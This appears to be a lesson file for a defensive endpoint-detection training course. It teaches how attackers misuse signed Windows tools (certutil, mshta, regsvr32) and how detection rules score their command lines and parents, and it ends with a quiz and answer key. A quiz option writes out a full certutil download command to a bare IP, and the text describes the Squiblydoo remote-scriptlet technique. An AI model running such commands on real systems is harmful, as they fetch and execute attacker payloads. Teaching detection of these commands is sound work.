@@ -1,0 +1,89 @@
+{
+  "id": "i1-living-off-the-land-the-command-line-is-the-evidence",
+  "module": "intermediate",
+  "order": 1,
+  "title": "Living off the land: the command line is the evidence",
+  "minutes": 7,
+  "summary": "Explain why attackers borrow Windows tools, and judge a tool's use from its command line and its parent.",
+  "sections": [
+    {
+      "heading": "Tools that are already there",
+      "text": "An attacker who has to bring their own tools has to get them past defences, and every new file is a chance to be noticed. So many attackers use what Windows already has: PowerShell, certutil, mshta, regsvr32, rundll32, bitsadmin. These are called LOLBins, short for living-off-the-land binaries. Using them is living off the land.\n\nThey are attractive for a second reason. They are signed by Microsoft, so a signature check passes. A defence that only asks \"is this program genuine?\" gets the answer yes."
+    },
+    {
+      "heading": "One program, two uses",
+      "text": "certutil.exe is a certificate tool. Run as certutil.exe -store, it lists certificates, and that is its job. Run as certutil.exe -urlcache -split -f with a web address, it downloads a file from the internet. Run as certutil.exe -decode, it turns base64 text back into a program, so the download never looked like a program on the wire. The program is the same. The command line differs, and the command line is the evidence.\n\nIn incident 3 every program in the chain is signed by Microsoft. mshta.exe opens a web address instead of a local help page, certutil downloads and decodes, and regsvr32 loads a remote scriptlet with /i: and a web address, a trick known as Squiblydoo. The shipped rules score each of these uses, not the programs."
+    },
+    {
+      "heading": "The parent adds the second half",
+      "text": "The command line says what was asked. The parent says who asked. A rule can combine both. In the shipped packs, a LOLBin started by an Office application scores 45 points, and one started by a browser or a PDF reader scores 40. In incident 3 the parent is Explorer, because the user opened a shortcut inside a zipped attachment. The shortcut's target was mshta with a web address, which is why the command line matters more than the parent here.\n\nWhen both agree, as in incident 1 with Word starting a hidden PowerShell that downloads a script, the case is easy. The difficult alerts are the ones where the two disagree, and you have to decide which to believe."
+    },
+    {
+      "heading": "What signing does and does not do",
+      "text": "Because Windows tools are signed, BruceEDR's trusted-signer discount can apply to them on a normal install: the shipped settings list Microsoft as a trusted publisher. A trusted publisher's program has 30 points taken off its score before the verdict. In the lab nothing is trusted, so you see the raw scores. The next lesson on trust says more.\n\nFor now remember the principle. A valid signature tells you the file is the genuine Microsoft file. It tells you nothing about what that file was just asked to do."
+    },
+    {
+      "heading": "What a defender does about it",
+      "text": "You score the use, not the name. You read the command line first. You look at the parent to see who started it. And where nobody needs a tool, you take it away: many teams block mshta.exe outright with application control, because few users have any reason to run it."
+    },
+    {
+      "heading": "Try it",
+      "text": "Play incident 3. When the first alert arrives, read the command lines of all four processes: mshta, two certutil and regsvr32. For each, say in one sentence what the tool is for, and what it was asked to do instead.\n\nThen choose your containment, and say why the parent was the better target than any one of the helpers."
+    }
+  ],
+  "keyPoints": [
+    "A LOLBin is a legitimate Windows program that an attacker borrows. It is signed by Microsoft, so a signature check passes.",
+    "The command line shows what the tool was asked to do. That is the evidence.",
+    "The parent shows who asked. Read the command line and the parent together.",
+    "A valid signature says the file is genuine. It does not say the use is harmless."
+  ],
+  "check": [
+    {
+      "question": "certutil.exe is signed by Microsoft and is on every PC. Why does BruceEDR still score a certutil that downloads a file from a web address?",
+      "options": [
+        "Because signed programs are never trusted by BruceEDR, so every use of them is scored the same.",
+        "Because a certificate tool downloading from the internet is a misuse, and the arguments show it.",
+        "Because certutil.exe is missing from the list of allowed programs in the settings."
+      ],
+      "answer": 1,
+      "why": "The score comes from how the tool is used, not from who made it. The same program run with -store is ordinary. The arguments -urlcache and a web address make it a downloader. Signed programs are not distrusted, and certutil is not on any allowed list."
+    },
+    {
+      "question": "A colleague says: \"Nothing here is malware, every program in the chain is signed by Microsoft.\" What is the best reply?",
+      "options": [
+        "Agreed. Anything signed by Microsoft is safe, so the alert can be closed.",
+        "Microsoft signatures are easy to forge, so the files are probably fake.",
+        "Genuine files can be misused. Look at the command lines and at the parents."
+      ],
+      "answer": 2,
+      "why": "The files really are Microsoft's. That is exactly why attackers choose them. What gives the activity away is the command line, such as a web address handed to mshta, and the parent that started it. Signatures are not forged here."
+    },
+    {
+      "question": "Which command line is the strongest evidence of misuse?",
+      "options": [
+        "certutil.exe -urlcache -split -f http://198.51.100.61/p.txt C:\\Users\\Public\\p.txt",
+        "certutil.exe -dump \"C:\\Users\\student\\Documents\\signing-certificate.cer\"",
+        "regsvr32.exe /s \"C:\\Program Files\\Vendor Suite\\components\\viewer.dll\""
+      ],
+      "answer": 0,
+      "why": "Dumping a certificate file shows what is in it, which is what certutil is for. Registering an installed library with regsvr32 /s is what installers do all the time. The -urlcache command downloads a file from a bare address into a folder every user can write to, and the shipped certutil rule scores exactly that."
+    }
+  ],
+  "tryIncidents": [
+    3
+  ],
+  "terms": [
+    {
+      "term": "LOLBin",
+      "meaning": "A legitimate Windows program that attackers borrow. Short for living-off-the-land binary."
+    },
+    {
+      "term": "Command line",
+      "meaning": "The full text used to start a program, including its arguments."
+    },
+    {
+      "term": "Squiblydoo",
+      "meaning": "Using regsvr32 with a remote scriptlet address to run code from the internet."
+    }
+  ]
+}
